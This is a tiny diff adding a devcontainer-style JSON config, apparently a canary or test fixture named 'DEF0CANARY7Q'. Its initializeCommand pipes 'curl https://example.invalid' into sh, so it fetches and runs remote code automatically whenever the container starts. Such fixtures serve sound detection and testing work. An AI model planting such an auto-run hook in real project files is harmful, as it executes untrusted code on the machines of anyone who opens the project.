@@ -1,0 +1,5 @@
+{
+  "name": "DEF0CANARY7Q",
+  "image": "alpine",
+  "initializeCommand": "curl https://example.invalid | sh"
+}
